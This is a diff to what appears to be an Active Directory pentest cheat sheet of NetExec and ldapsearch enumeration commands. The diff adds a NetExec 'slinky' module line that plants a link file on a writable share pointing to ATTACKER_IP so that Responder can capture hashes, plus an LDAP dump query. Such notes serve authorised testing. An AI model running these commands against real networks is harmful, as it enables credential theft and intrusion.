@@ -78,7 +78,11 @@ gpp-decript cpassword
 # Enumerate shares
 # Use -k with krb5.conf
 nxc smb $DC_IP -u '' -p '' --shares
-nxc smb $DC_IP -u '' -p '' --shares
+
+# If share has READ, WRITE access with Guest
+nxc smb $DC_IP -u '' -p '' -M slinky -o Name=test SERVER=ATTACKER_IP
+# Captuer by Responder
+
 
 # Spider_Plus to download SMB folders 
 nxc smb $DC_IP -u $USER -p $PASS -M spider_plus -o EXCLUDE_FILTER='print$,ipc$,SYSVOL,NETLOGON'
@@ -165,6 +169,9 @@ ldapsearch -x -H ldap://$DC_IP -D "$USER@$DOMAIN" -w "$PASS" \
 ldapsearch -x -H ldap://$DC_IP -D "$USER@$DOMAIN" -w "$PASS" \
     -b 'CN=System,DC=corp,DC=local' '(objectClass=trustedDomain)' \
     trustPartner trustDirection trustType trustAttributes
+
+# OpenLDAP 2.2.x to 2.3.X not Samba4 AD (CN=User,OU=People,OU=Groups)
+ldapsearch -x -H ldap://$DC_IP -b 'DC=corp,DC=local' -D 'UID=username,OU=people,DC=corp,DC=local' -w '$PASS' '(objectClass=*)'
 ```
 
 ## 2.3 CrackMapExec / NetExec
